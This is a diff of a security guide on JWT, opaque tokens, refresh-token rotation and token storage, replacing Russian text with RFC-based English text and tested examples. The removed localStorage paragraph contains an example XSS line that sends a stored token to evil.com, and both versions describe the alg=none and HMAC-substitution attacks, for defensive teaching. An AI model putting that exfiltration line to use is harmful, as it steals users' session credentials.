-| Размер подписи | 32 байта | 256 байт | 64 байта |
-| Микросервисы | Нет (shared secret) | Да | Да |
-| Когда использовать | Монолит, 1 сервис | Микросервисы, legacy | Новые проекты |
+### HttpOnly reduces one theft path, not same-origin authority
 
-### JWS vs JWE: подпись vs шифрование
+An HttpOnly cookie cannot normally be read through `document.cookie`. A malicious same-origin script can still call an API with the automatically attached cookie, read data available to that origin, obtain a page's CSRF token, and perform an allowed operation. Preventing direct credential extraction is useful; it is not a complete XSS defense.
 
-Важно понимать разницу между JWS (JSON Web Signature) и JWE (JSON Web Encryption). Когда говорят "JWT", в 95% случаев имеют в виду JWS -- токен с подписью. JWS гарантирует целостность и подлинность, но не конфиденциальность: payload читаем.
+JavaScript memory also does not make a credential immune to malicious code executing in the same application. An attacker can observe accessible values, intercept future calls, or invoke the application's authenticated capabilities. LocalStorage and sessionStorage expose their values to same-origin script, and persistent storage can extend the theft window. A closure can reduce accidental exposure without creating a security boundary against arbitrary same-origin execution.
 
-JWE -- это зашифрованный токен. Payload зашифрован, и прочитать его может только обладатель ключа расшифровки. JWE используется редко: в тех случаях, когда payload содержит данные, которые не должны быть видны промежуточным узлам (прокси, CDN, логирование). Пример: токен с медицинскими данными пациента.
+For a browser application with a backend, a server-held provider token and a protected browser session may reduce the provider credential exposed to JavaScript. If the browser must hold an access token, document the resulting XSS, reload, refresh, and revocation behavior. There is no single hybrid arrangement that is universally safest or an industry mandate for every application.
 
-На практике большинство систем используют JWS: payload содержит только user ID и роль, которые не являются секретом. Если данные нуждаются в конфиденциальности -- их лучше не включать в токен вообще, а запрашивать отдельным защищённым API-вызовом.
+## JWT is a claims format with a validation profile
 
-Мы разобрали, КАК устроен JWT. Теперь разберём, ЧТО может пойти не так. Этот раздел -- самый важный для практики.
+[JSON Web Token, RFC 7519](https://www.rfc-editor.org/rfc/rfc7519.html), defines a claims representation that can be secured using JWS or JWE. A common compact signed JWS has three base64url-encoded parts: protected header, payload, and signature or MAC. A compact JWE has five parts and encrypts its content under its selected algorithms. Saying every JWT has three parts or is always readable is therefore incorrect.
 
----
+For a signed compact token, the protected header and payload contribute to the signing input. Base64url is an encoding, not encryption. A signature or MAC protects integrity and the relevant cryptographic authenticity under its trust assumptions; it does not keep the payload secret or prevent a bearer holder from copying the original artifact. A decoded payload remains untrusted until the intended cryptographic and semantic checks succeed.
 
-## JWT: подводные камни безопасности
+| Claim | Meaning to define and validate |
+|---|---|
+| `iss` | The expected issuer and its configured trust relationship |
+| `sub` | Subject identifier within the issuer's namespace |
+| `aud` | Intended recipient or recipients for this artifact |
+| `exp` | Expiration; acceptance must end according to the profile's time rules |
+| `nbf` | Earliest acceptable time when present and applicable |
+| `iat` | Issuance time, with any age or future-time rule defined by the profile |
+| `jti` | Token identifier, useful only with a protocol that gives it a purpose |
 
-### Algorithm confusion attack
+Registered claims are not all universally mandatory in base JWT. A particular token profile determines which must exist and how to interpret them. [RFC 9068](https://www.rfc-editor.org/rfc/rfc9068.html) defines a JWT access-token profile with additional requirements. OpenID Connect defines different ID-token requirements and an intended client audience. A valid signature does not make an ID token acceptable as an API credential.
 
-Это одна из самых опасных уязвимостей в истории JWT, приведшая к серии CVE в 2015-2017 годах. Атака эксплуатирует алгоритм `"alg": "none"` и путаницу между HS256 и RS256.
+A `jti` is not automatic replay protection. An ordinary access token is often reusable until it expires or is revoked. A one-use proof or transaction needs a replay record, binding, and retention rule. Similarly, a `role` claim may describe state at issuance; it does not prove that the user still holds that role or can access the requested object now.
 
-**Атака "none":** Спецификация RFC 7519 разрешает `"alg": "none"` -- JWT без подписи. Предназначено для случаев, когда токен уже защищён другим способом (например, внутри TLS-канала). Ранние библиотеки JWT принимали `"alg": "none"` без проверки. Злоумышленник мог взять любой JWT, заменить алгоритм на `"none"`, удалить подпись -- и токен принимался как валидный. Это как если бы пограничник принимал паспорта с пометкой "голограмма не требуется".
+### Keys separate signing authority from verification
 
-**HS256/RS256 confusion:** Сервер подписывает токены RS256 (приватный ключ). Публичный ключ доступен через JWKS endpoint. Злоумышленник скачивает публичный ключ, создаёт новый JWT с `"alg": "HS256"` и подписывает его публичным ключом как HMAC-секретом. Уязвимая библиотека видит `"alg": "HS256"`, берёт "ключ" (публичный RSA-ключ) и проверяет HMAC -- подпись совпадает. Это классический пример атаки, когда доверие к данным внутри токена (header) используется против системы.
+HS256 uses HMAC-SHA256 with a shared secret. Any verifier possessing that secret can also create MACs accepted under it, so distributing the secret distributes issuing authority. RS256 and ES256 separate a signing private key from a verification public key. A service that receives only the public key cannot mint accepted signatures merely from that public information.
 
-Защита: всегда явно указывать ожидаемый алгоритм при верификации, никогда не принимать алгоритм из header на веру. Следующий код-пример демонстрирует разницу между уязвимым и безопасным подходом к верификации JWT.
+That separation is useful, but does not make every asymmetric design correct or every HMAC deployment wrong. A compromised verifier can still ignore its own authorization checks, leak data, or misuse credentials it holds. Algorithm selection also depends on ecosystem compatibility, key management, hardware support, and the governing profile. Avoid universal claims that one family is always fastest or mandatory for all new projects.
 
-```typescript
-// ❌ УЯЗВИМО: алгоритм берётся из токена
-const payload = jwt.verify(token, publicKey);
+For an illustrative RSA-2048 RS256 signature, the raw signature is 256 bytes; ES256 uses a 64-byte JOSE signature representation. Encoded token size additionally depends on base64url expansion, claims, headers, and representation. Those numbers are not a generic security-strength ratio between key lengths. Measure actual artifact size and client/server limits rather than assuming every JWT is at least five hundred bytes.
 
-// ✅ БЕЗОПАСНО: алгоритм задан явно
-const payload = jwt.verify(token, publicKey, {
-  algorithms: ['RS256'],  // Только RS256, ничего другого
-  issuer: 'auth.example.com',
-  audience: 'api.example.com'
+### Do not let untrusted metadata select trust
+
+[JWT BCP, RFC 8725](https://www.rfc-editor.org/rfc/rfc8725.html), calls for algorithm verification, issuer/audience checks, explicit typing where appropriate, and mutually exclusive validation rules for different JWT uses. Configure accepted algorithms and keys from trusted application policy. Do not accept `alg=none` as an authenticated session merely because the network uses TLS, and do not treat a public RSA key as an HMAC secret when the token asks for another algorithm.
+
+A `kid` can select from a configured issuer key ring, but it is untrusted input. Bound its size and lookup behavior. Do not turn a received `jku`, `x5u`, issuer string, or key identifier into an arbitrary network fetch. A configured JWKS endpoint needs transport validation, bounded caching and refresh, rotation behavior, and handling for unknown keys. Parsing metadata to choose a candidate key does not itself verify the token.
+
+Key rotation requires overlap and retirement rules. Keep a verification key available for the intended validity period of artifacts signed under it, unless compromise requires a deliberate invalidation. Unknown-key refresh needs rate limiting so arbitrary identifiers do not trigger a network storm. Removing a compromised key can invalidate many artifacts, but does not undo already performed operations or force an independent verifier to refresh immediately.
+
+## Execute cryptographic and semantic negative cases
+
+The [JOSE contract](examples/jose_contract.mjs) uses the real `jose` **6.2.13** library with Node **25.4.0**, ephemeral RSA keys, and a fixed test clock. Its local access-token policy fixes RS256, issuer, audience, type `at+jwt`, and required claims. A fixed local `kid` ring provides key selection without any network lookup. Additional shape checks constrain the fixture's subject, client, and scope strings. This is a tested local policy, not a certification of every RFC 9068 requirement or an external provider.
+
+```bash
+node 300-systems/security/examples/jose_contract.mjs /absolute/path/to/node_modules/jose/dist/webapi/index.js
+```
+
+A small complete signed-token example shows the two sides of the contract. Run it as an ES module with the pinned `jose` dependency installed. The verifier fixes its algorithm and recipient independently of the received header:
+
+```javascript
+import { generateKeyPair, SignJWT, jwtVerify } from 'jose';
+
+const { privateKey, publicKey } = await generateKeyPair('RS256');
+const now = Math.floor(Date.now() / 1000);
+const token = await new SignJWT({ client_id: 'demo-client', scope: 'documents:read' })
+  .setProtectedHeader({ alg: 'RS256', typ: 'at+jwt' })
+  .setIssuer('https://issuer.example')
+  .setSubject('alice')
+  .setAudience('https://api.example')
+  .setIssuedAt(now)
+  .setExpirationTime(now + 60)
+  .setJti('demo-token')
+  .sign(privateKey);
+
+const { payload } = await jwtVerify(token, publicKey, {
+  algorithms: ['RS256'],
+  issuer: 'https://issuer.example',
+  audience: 'https://api.example',
+  typ: 'at+jwt',
+  requiredClaims: ['iss', 'sub', 'aud', 'exp', 'iat', 'jti', 'client_id'],
 });
+if (payload.sub !== 'alice') throw new Error('unexpected subject');
+// The API must still authorize the requested document and action.
 ```
 
-Этот фрагмент демонстрирует ключевой принцип: никогда не доверять данным, которые контролирует клиент. Header JWT контролируется тем, кто создал токен -- а это может быть злоумышленник. Параметр `algorithms` фиксирует белый список допустимых алгоритмов на стороне сервера. Дополнительная проверка `issuer` и `audience` ограничивает область действия токена.
+These ephemeral keys make the example self-contained; a real issuer/verifier pair uses its managed trust configuration and the complete token profile. The negative-case suite exercises the refusal behavior that a successful example alone cannot show.
 
-### Payload -- не зашифрован
+The [package manifest](examples/package.json) and [dependency lock](examples/package-lock.json) pin the dependency. Copy them into a disposable directory, install with `npm ci --prefix /path/to/that/directory --ignore-scripts --no-audit --no-fund`, and pass its module path to the runner above. This keeps generated dependencies outside the vault.
 
-Это повторяется в каждом руководстве по JWT, и каждый год кто-то совершает эту ошибку. Base64URL -- это кодировка для транспорта, не шифрование. Любой может декодировать payload без ключа. Хранение в JWT паролей, номеров кредитных карт, персональных данных (PII), медицинской информации -- грубое нарушение безопасности и, в юрисдикциях с GDPR, законодательства.
+Twenty-one checks include a valid artifact, readable signed claims, ordinary access-token reuse, wrong issuer/audience, expired and boundary-time tokens, future `nbf`, missing required expiration/client identifier, wrong token type, unknown key, wrong signing key, HMAC substitution, an unsigned artifact with otherwise matching metadata, changed payload, nonstring subject, excessive size, clock tolerance, current-state revocation, and encrypted content.
 
-### Утечка токенов
+The same test verifies that a compact JWE has five parts, cannot be decoded as an ordinary signed payload, decrypts under the intended key, and fails under another key. Encryption alone does not always establish the sender's identity: if anyone can encrypt to a recipient's public key, the recipient still needs the required sender-authentication or nested-signature protocol. The fixture uses a shared encryption key and makes no claim about an arbitrary public-key JWE design.
 
-JWT как bearer token (токен на предъявителя) даёт доступ любому, кто им владеет. Утечка токена эквивалентна утечке пароля, но хуже: пароль можно поменять мгновенно, а JWT действует до истечения срока. Векторы утечки: заголовок Referer (если токен в URL query parameter, он попадёт в Referer при переходе на другой сайт), серверные логи (access logs часто содержат заголовки запросов), история браузера (если токен в URL), фронтенд-код в открытых репозиториях (hardcoded tokens).
+Keep required claims separate from token issuance convenience methods. A library's decoder or verifier defaults may not require the expiration or purpose your application expects. Also avoid claiming a particular omitted option is necessarily exploitable in every modern library; defaults and key-type checks vary. The negative cases establish the configured behavior of this exact version.
 
-### Проблема отзыва
+## Opaque access tokens and introspection
 
-Это фундаментальный trade-off JWT. Stateless означает: сервер не хранит информацию о выданных токенах. Следствие: сервер не может "забыть" токен до истечения его срока. Если пользователь нажал "Выйти", его JWT продолжает работать. Если аккаунт скомпрометирован, JWT продолжает работать. Если пользователь сменил пароль -- JWT, выданный до смены пароля, продолжает работать.
+An opaque access token is interpreted by its authority rather than by its recipient's claim decoder. The resource server can resolve it directly or use a protocol such as [OAuth token introspection, RFC 7662](https://www.rfc-editor.org/rfc/rfc7662.html). It must still validate the returned activity, recipient, scope, and other applicable conditions, authenticate to the authority as required, and enforce resource policy.
 
-Это как паспорт с голограммой: если страна хочет его аннулировать, пограничник не узнает об этом, просто посмотрев на голограмму. Нужна система чёрных списков -- а это возвращает нас к серверному хранилищу.
+Opaque does not mean “must be in a header,” and JWT does not mean “must be locally accepted without state.” Both representations can be combined with online checks. Opaque references can reduce data exposed inside the credential, but a stolen valid bearer still grants its presentation authority. An introspection cache also introduces a revocation window; the authority's current record is not automatically consulted on every request.
 
-### Размер токена
+Choose the resolution and availability contract deliberately. On an authority failure, accepting stale or unverified identity can grant unintended access; denying all requests can reduce availability. Bound caches and failure behavior according to the operation's assurance and freshness requirements. A token format cannot resolve that policy choice on its own.
 
-Session ID -- это 32-64 символа. JWT -- от 500 байт до нескольких килобайт, в зависимости от количества claims и алгоритма подписи (RS256 добавляет ~256 байт подписи). JWT отправляется с каждым HTTP-запросом. В приложении с десятками запросов в минуту это ощутимый трафик, особенно на мобильных устройствах с лимитированным трафиком.
+## Renewal and refresh-token families
 
----
+An access token can expire without forcing the user to repeat the full authentication ceremony if an authorized renewal mechanism exists. A refresh token is presented to the authorization server under its client and grant rules, not indiscriminately to every resource API. Its lifetime and storage depend on the risk and product; five-minute access tokens and thirty-day refresh tokens are examples of policies, not universal standards.
 
-## Opaque tokens
+[OAuth Security BCP, RFC 9700 §4.14](https://www.rfc-editor.org/rfc/rfc9700.html#section-4.14), explains refresh-token protection and replay detection. For public clients, its guidance requires sender-constrained refresh tokens or rotation under the stated requirements. Rotation replaces the presented refresh credential with a new one and invalidates the previous credential while retaining the relationship needed to detect reuse.
 
-Мы разобрали два полюса: sessions (всё на сервере) и JWT (всё в токене). Opaque tokens -- это третий подход, занимающий среднюю позицию.
-
-### Что такое opaque token
-
-Opaque token -- это криптографически случайная строка (обычно 256 бит, закодированная в hex или base64), которая сама по себе не содержит никаких данных. Как и session ID, она требует обращения к серверу для валидации. Как и JWT, она передаётся в заголовке `Authorization: Bearer <token>`, а не в cookie.
-
-Название "opaque" (непрозрачный) отражает ключевое свойство: глядя на токен, невозможно извлечь информацию о пользователе. Это противоположность JWT, который прозрачен -- payload читается кем угодно.
-
-### Когда использовать opaque tokens вместо JWT
-
-Opaque tokens предпочтительны в трёх сценариях. Первый: когда требуется мгновенный отзыв без задержки. Второй: когда утечка информации из токена недопустима (JWT payload читаем). Третий: когда система уже имеет централизованное хранилище и дополнительный lookup не является проблемой.
-
-| Критерий | JWT | Opaque token |
-|----------|-----|-------------|
-| Данные внутри | Да (claims) | Нет |
-| Валидация без сервера | Да (проверка подписи) | Нет (нужен lookup) |
-| Мгновенный отзыв | Нет (ждать exp) | Да (удалить из store) |
-| Утечка информации | Да (payload читаем) | Нет |
-| Размер | 500+ байт | 32-64 байта |
-| Горизонтальное масштабирование | Отлично (stateless) | Нужен shared store |
-| Микросервисы | Каждый сервис проверяет сам | Нужен auth-сервис для проверки |
-
-На практике гибридный подход стал стандартом: JWT как access token (для быстрой валидации без сетевых вызовов) и opaque token как refresh token (для безопасного долгосрочного хранения с возможностью отзыва).
-
----
-
-## Refresh token patterns
-
-### Зачем нужны refresh tokens
-
-Проблема: короткоживущие access tokens (5-15 минут) -- хорошо для безопасности (если токен украден, он быстро истекает), но плохо для UX (пользователь "разлогинивается" каждые 15 минут). Долгоживущие access tokens -- хорошо для UX, но плохо для безопасности.
-
-Refresh token -- это компромисс. Access token живёт 5-15 минут и используется для доступа к API. Refresh token живёт 7-30 дней и используется только для получения нового access token. Если access token украден, у злоумышленника есть максимум 15 минут. Если refresh token украден -- его можно отозвать (он хранится в серверной базе).
-
-### Token rotation
-
-Простейшая схема: клиент отправляет refresh token → сервер возвращает новую пару (access + refresh), старый refresh token становится недействительным. Это называется refresh token rotation.
-
-Ротация решает важную проблему: если злоумышленник перехватил refresh token, легитимный пользователь и злоумышленник начинают "гонку". Кто первый использует refresh token -- получит новую пару. Второй получит ошибку, потому что старый токен уже недействителен.
-
-### Token families и обнаружение компрометации
-
-Продвинутая стратегия: каждый refresh token принадлежит "семье" (token family), привязанной к изначальному логину. Все ротации внутри одной семьи отслеживаются.
-
-Если сервер получает уже использованный refresh token (повторное использование), это сигнал компрометации: злоумышленник и легитимный пользователь оба пытаются обновить токены. В этом случае сервер аннулирует всю token family -- все refresh tokens этой сессии становятся недействительными. Пользователь должен залогиниться заново, но злоумышленник теряет доступ.
-
-```
-Token Family: обнаружение компрометации
-
-Нормальный сценарий:
-  Login → RT₁ → RT₂ → RT₃ → RT₄  (каждый используется один раз)
-
-Сценарий компрометации:
-  Login → RT₁ → RT₂ ─┬─ Пользователь: RT₂ → RT₃ (ОК)
-                      │
-                      └─ Злоумышленник: RT₂ → ОШИБКА!
-                         (RT₂ уже использован)
-
-                         Сервер: RT₂ использован повторно!
-                         → Аннулировать ВСЮ семью
-                         → RT₃ тоже недействителен
-                         → Всем: повторный логин
+```mermaid
+flowchart LR
+    A[Refresh token R1] -->|Atomic renewal| B[Mark R1 used and create R2]
+    B --> C[Return new credentials]
+    A -->|Later reuse| D[Recognize used token in the same family]
+    D --> E[Apply replay policy and revoke family]
+    E --> F[R2 cannot renew under that family]
 ```
 
-### Deny-list в Redis
+The server must serialize concurrent renewal decisions. If both requests read “unused” before either marks it used, they can create two valid descendants. The [SQLite exercise](examples/auth_state_lab.py) checks and changes state in one `BEGIN IMMEDIATE` transaction. It retains token digests and family linkage, enforces a family expiration, and commits the family revocation before returning a replay result. Throwing an exception inside a transaction that rolls back would accidentally undo that revocation.
 
-Для отзыва refresh tokens используется deny-list (чёрный список) в Redis. При отзыве токена его jti (уникальный идентификатор) добавляется в Redis с TTL, равным оставшемуся времени жизни токена. При каждом refresh-запросе сервер проверяет, нет ли jti в deny-list. Redis здесь идеален: субмиллисекундные запросы, автоматическое удаление по TTL (не нужно чистить список вручную).
+### Reuse is evidence of a conflict, not proof of an attacker
 
-Это компромисс: мы добавляем серверное хранилище, частично теряя stateless-природу JWT. Но deny-list гораздо компактнее, чем полноценный session store: в нём хранятся только отозванные токены (единицы в день), а не все активные сессии (тысячи одновременно).
+A stolen refresh credential and a legitimate client can race, but a client retry after losing the successful response can produce the same observation. Concurrent browser tabs can do so too. The exercise deliberately uses a conservative policy: the first request can succeed, a reuse revokes the family, and even the newly issued descendant can no longer renew. Its test proves that outcome for two concurrent requests and for a lost acknowledgement.
 
----
+An implementation can define a different bounded retry/overlap policy, but must explain what it preserves and what replay opportunity it introduces. Single-flight refresh in one client can reduce accidental races without solving every multi-tab, multi-device, or network-retry case. Retaining used-token lineage until its detection window ends is part of the protocol; deleting it immediately changes reuse into an unrecognized token.
 
-## Хранение токенов на клиенте
+Revoking a refresh family prevents future renewal through that family. It does not automatically invalidate access tokens already issued from it. For a stronger objective, connect the resource server to current session/grant state or another revocation mechanism. [RFC 7009](https://www.rfc-editor.org/rfc/rfc7009.html) defines OAuth token revocation behavior, while the deployment determines propagation and access-token consequences under the protocol's rules.
 
-Мы разобрали серверную сторону: как создавать, подписывать и проверять токены. Но не менее важно, ГДЕ клиент хранит полученный токен. Неправильное хранение -- самая частая причина утечки токенов.
+## Revocation, caches, and operations already admitted
 
-### Браузер: четыре варианта
+A deny-list can reject a known token identifier. An allow-list can require a known active record. A session/account epoch can invalidate a set of issued artifacts. Key retirement can reject artifacts under a key. These mechanisms differ in granularity and failure behavior; none has an inherent universal size or latency advantage. A deny-list may be large during an incident, while an epoch may be compact but require a lookup and careful scope.
 
-**localStorage** -- персистентное хранилище, доступное через JavaScript API `window.localStorage`. Данные сохраняются при закрытии вкладки и перезагрузке. Главная уязвимость: любой JavaScript-код на странице может прочитать localStorage. XSS-уязвимость (внедрение вредоносного скрипта) означает кражу токена одной строкой: `fetch('https://evil.com?token=' + localStorage.getItem('token'))`. Для sensitive tokens localStorage недопустим.
+If a recipient caches an old epoch, it can continue accepting artifacts that a current-state lookup would reject. The JOSE test holds a cached epoch, changes the authoritative value, and demonstrates that cryptographic verification still succeeds. The artifact is unchanged; the missing decision is freshness. Define a maximum allowed stale interval and what happens when invalidation is delayed or the authority is unavailable.
 
-**sessionStorage** -- аналог localStorage, но данные удаляются при закрытии вкладки. Те же XSS-риски, плюс неудобство: открытие новой вкладки требует повторной аутентификации.
+Long-lived connections need their own lifecycle. A WebSocket authenticated at connection establishment does not necessarily recheck a user's removal before every later action. Downloads, queued jobs, and already admitted transactions also cross time. Recheck at the protected effect or carry an explicitly bounded authorization/reservation contract. [Auth Authorization Models](auth-authorization-models.md) connects that to resource revisions, policy changes, and conditional database updates.
 
-**httpOnly Secure cookie** -- cookie с флагами `httpOnly` (недоступен из JavaScript) и `Secure` (отправляется только по HTTPS). JavaScript не может прочитать этот cookie -- XSS не приводит к краже токена. Браузер автоматически включает cookie в каждый запрос к домену. Минус: cookies уязвимы для CSRF, поэтому требуют дополнительной защиты (SameSite, CSRF tokens).
+Proof-of-possession mechanisms such as [DPoP, RFC 9449](https://www.rfc-editor.org/rfc/rfc9449.html), bind use to a key and request-proof protocol. They reduce damage from a credential copied without the bound key. They do not replace audience validation, object authorization, replay handling, TLS, or a revocation objective, and a thief who can also use the key has a different capability than a thief who only reads a token string.
 
-**In-memory (переменная в JavaScript)** -- токен хранится в переменной, не записывается ни в cookie, ни в storage. Самый безопасный вариант: JavaScript-переменная недоступна из другого скрипта (нет глобальных window-свойств), не сохраняется на диск, исчезает при закрытии вкладки или обновлении страницы. Минус: при каждом обновлении страницы (F5) токен теряется.
+## Native storage protects a different boundary
 
-### Современный гибридный подход
+A native application can use system credential storage and protected keys, but remains exposed to device compromise, instrumentation, backup mistakes, and application bugs. Some native products also embed web content, so “mobile has no JavaScript and no XSS” is not a valid general rule.
 
-Индустрия пришла к гибридной схеме, которая комбинирует преимущества разных методов. Access token хранится in-memory (в JavaScript-переменной или в замыкании). Refresh token хранится в httpOnly Secure SameSite cookie. При обновлении страницы (F5) access token теряется. Браузер автоматически отправляет cookie с refresh token на endpoint `/refresh`. Сервер проверяет refresh token, возвращает новый access token. Клиент сохраняет новый access token в память.
+[Android Keystore](https://developer.android.com/privacy-and-security/keystore) stores and constrains cryptographic keys. Hardware-backed key material may be non-exportable while a compromised process can still request authorized operations with it. A bearer token encrypted by such a key becomes plaintext when the application uses it. StrongBox is an optional hardware-backed facility, not a guarantee that every Android 9-or-later device stores every key there.
 
-```
-Гибридный подход: token storage
+Apple's [Keychain protection guide](https://support.apple.com/guide/security/keychain-data-protection-secb0694df1a/web) describes separate metadata and secret-value protection and accessibility classes. Choose foreground/background and backup/migration behavior intentionally. A `ThisDeviceOnly` class and a synchronizable credential have different lifecycle goals; a single most-secure option cannot be prescribed without the application's recovery and access requirements.
 
-  ┌─────────────────────────────────────────────────┐
-  │ БРАУЗЕР                                          │
-  │                                                  │
-  │  ┌──────────────┐    ┌────────────────────────┐ │
-  │  │ JS Memory    │    │ httpOnly Cookie          │ │
-  │  │              │    │                          │ │
-  │  │ accessToken  │    │ refreshToken             │ │
-  │  │ = "eyJ..."   │    │ (невидим для JS)         │ │
-  │  │              │    │                          │ │
-  │  │ ⚡ Быстро     │    │ 🔒 Защищён от XSS       │ │
-  │  │ ❌ Теряется   │    │ ✅ Переживает F5         │ │
-  │  │    при F5     │    │ ⚠  Нужен SameSite       │ │
-  │  └──────┬───────┘    └───────────┬──────────────┘ │
-  │         │                        │                │
-  └─────────┼────────────────────────┼────────────────┘
-            │                        │
-  API-запросы:                Refresh при F5:
-  Authorization: Bearer xxx   Cookie автоматически
-  (из переменной)            отправляется браузером
-            │                        │
-            ▼                        ▼
-  ┌───────────────┐          ┌──────────────┐
-  │  API Server   │          │ Auth Server  │
-  │ (проверяет    │          │ (выдаёт      │
-  │  подпись JWT) │          │  новый AT)   │
-  └───────────────┘          └──────────────┘
+The Android [`EncryptedSharedPreferences` reference](https://developer.android.com/reference/androidx/security/crypto/EncryptedSharedPreferences) now marks that API deprecated. Avoid presenting an old library wrapper as the current universal recommendation, and avoid interpreting deprecation as permission to put bearer secrets in plaintext preferences. Follow the current platform design, minimize retained credentials, and test restore, reinstall, lock-state, and recovery behavior on the supported devices. Those platform journeys are outside this chapter's local fixture evidence.
+
+## Compare complete architectures
+
+| Design | Useful property | Additional obligations |
+|---|---|---|
+| Browser session with opaque cookie | Server controls current session state and browser can withhold the value from script | Store availability/freshness, CSRF, XSS, fixation prevention, lifecycle and object policy |
+| Locally verified signed access token | Recipients can validate an assertion under configured keys without a per-token authority round trip | Purpose/issuer/audience validation, key lifecycle, stale claims, revocation objective, exposure control |
+| Opaque API access token with resolution | Authority can supply current token/grant state and minimize embedded claims | Resolution authentication, latency, caching/failure policy, recipient/scope enforcement |
+| Browser access token plus renewable credential | Can support a client that must call an API directly | Client exposure, bounded refresh concurrency, CSRF on ambient renewal, replayable request and logout rules |
+
+The surrounding architecture determines complexity and cost. A session store can serve multiple replicas, but needs capacity and failure planning. A local verifier still depends on keys, configuration, clocks, and often current authorization data. A refresh family adds durable state even when the access token is self-contained. Do not call a whole system stateless merely because one verification step avoids a lookup.
+
+## Reproduce the lifecycle evidence
+
+Run the [state tests](examples/test_auth_state_lab.py) with Python from the vault root:
+
+```bash
+python3 -m unittest discover -s 300-systems/security/examples -p test_auth_state_lab.py -v
 ```
 
-Следующий пример демонстрирует клиентскую часть гибридного подхода: как управлять access token в памяти и автоматически обновлять его через refresh token в cookie.
+Twenty-three tests cover token-digest storage, distinct issuance, unknown credentials, server-side logout, later login, idle/absolute expiration, session-bound CSRF, rejected-request activity, account epochs, disabled accounts, issuer namespaces, store reopening, invalid time, single-use renewal, committed reuse revocation, concurrency, lost acknowledgement, fixed family expiration, unrelated-family isolation, and account disablement. SQLite models the state transaction; it is not a production session service or a complete OAuth server.
 
-```typescript
-// Клиентская часть гибридного подхода
-let accessToken: string | null = null;  // Только в памяти
+The [HTTPS browser fixture](examples/browser_session_fixture.mjs) and [browser check](examples/browser_session_check.js) passed **eleven actual browser checks** in isolated contexts. They verify cookie attributes, HttpOnly visibility, automatic attachment, missing/wrong CSRF rejection, same-origin script authority, same-site/cross-site behavior, Origin rejection, and rejection of a copied cookie after server logout. The fixture intentionally seeds an identity without a real login ceremony. A generated self-signed certificate was accepted only in those owned test contexts; this is not a certificate-trust or production TLS test.
 
-async function apiCall(url: string, options: RequestInit = {}) {
-  if (!accessToken) {
-    // Первый запрос или после F5: получить новый AT
-    accessToken = await refreshAccessToken();
-  }
+The JOSE suite uses real cryptographic operations with ephemeral keys and a fixed clock. No provider tokens, external accounts, hardware keystores, production sessions, or paid model calls are involved. Source and dependency records identify the tested versions so later upgrades can rerun the same contracts.
 
-  const response = await fetch(url, {
-    ...options,
-    headers: {
-      ...options.headers,
-      'Authorization': `Bearer ${accessToken}`
-    }
-  });
+## Exercises and further reading
 
-  if (response.status === 401) {
-    // AT истёк: обновить через RT в cookie
-    accessToken = await refreshAccessToken();
-    return fetch(url, { /* повторить с новым AT */ });
-  }
+1. Copy a valid access token, then remove the user's role. Explain why signature verification can still succeed and identify the current authorization decision that must change.
+2. Lose the response after refresh rotation. Compare conservative family revocation with an explicitly bounded retry policy, including the replay and storage consequences.
+3. Move a JWT from an Authorization header into an automatically attached cookie. Describe the CSRF boundary that changes and the signature behavior that does not.
+4. Show a successful nullable result and a failed credential lookup in your application model. Ensure neither is confused with missing validation or an authority error that grants access.
+5. Remove a signing key, a session record, and a refresh family separately. State which existing credentials and operations each action actually affects.
+6. Design a browser/native storage lifecycle through reload, device lock, backup restore, and account recovery. State which properties require a real platform test rather than a local token exercise.
 
-  return response;
-}
+Use [RFC 7519](https://www.rfc-editor.org/rfc/rfc7519.html) for base JWT claims, [RFC 8725](https://www.rfc-editor.org/rfc/rfc8725.html) for defensive validation, and [RFC 9068](https://www.rfc-editor.org/rfc/rfc9068.html) for its specific access-token profile. Pair the [OWASP session](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html) and [CSRF](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html) guides with the actual browser tests. The [OAuth security BCP](https://www.rfc-editor.org/rfc/rfc9700.html) supplies refresh-token security requirements, while the [jose implementation](https://github.com/panva/jose) supplies the tested API behavior.
 
-async function refreshAccessToken(): Promise<string> {
-  // Cookie с RT отправляется автоматически (credentials)
-  const res = await fetch('/auth/refresh', {
-    method: 'POST',
-    credentials: 'include'  // Включить cookies
-  });
-  const data = await res.json();
-  return data.accessToken;   // Сохраняем только в переменную
-}
-```
-
-Этот код демонстрирует ключевую идею гибридного подхода: access token никогда не покидает JavaScript-переменную (не записывается в localStorage и не попадает в cookie). Refresh token никогда не покидает httpOnly cookie (JavaScript его не видит). Параметр `credentials: 'include'` указывает `fetch` включить cookies в запрос, даже если они httpOnly -- браузер делает это автоматически, но JavaScript не может прочитать значение.
-
-### Мобильные приложения
-
-На мобильных платформах ситуация иная: нет JavaScript, нет XSS, но есть свои угрозы (root/jailbreak, reverse engineering).
-
-**iOS Keychain** -- системное хранилище, защищённое аппаратным модулем Secure Enclave. Атрибут `kSecAttrAccessibleWhenUnlockedThisDeviceOnly` означает: токен доступен только когда устройство разблокировано, и не переносится на другие устройства при backup. Это наиболее безопасный вариант для iOS.
-
-**Android Keystore** -- аппаратно-защищённое хранилище ключей. Начиная с Android 9+, ключи могут храниться в аппаратном модуле StrongBox. Для хранения токенов используется `EncryptedSharedPreferences`, который шифрует данные ключом из Android Keystore. Без root-доступа извлечь данные невозможно.
-
----
-
-## Token versioning и blacklisting
-
-### Версионирование токенов
-
-Этот подход добавляет поле `tokenVersion` в запись пользователя в базе данных. При создании JWT текущая версия включается как claim. При проверке JWT сервер сравнивает версию в токене с версией в базе. Если пользователь нажал "Выйти со всех устройств", сервер увеличивает `tokenVersion` -- все существующие JWT с предыдущей версией мгновенно становятся недействительными.
-
-Следующий код демонстрирует реализацию token versioning на серверной стороне: middleware, который добавляет одну проверку к стандартной верификации JWT.
-
-```typescript
-// Token versioning: мгновенный отзыв всех токенов
-async function verifyWithVersion(token: string) {
-  const payload = jwt.verify(token, SECRET, {
-    algorithms: ['RS256']
-  });
-
-  // Дополнительная проверка: версия токена
-  const user = await db.users.findById(payload.sub);
-  if (payload.tokenVersion !== user.tokenVersion) {
-    throw new Error('Token revoked');  // Версия не совпадает
-  }
-
-  return payload;
-}
-
-// При "выйти со всех устройств":
-async function revokeAllTokens(userId: string) {
-  await db.users.update(userId, {
-    tokenVersion: db.raw('token_version + 1')
-  });
-}
-```
-
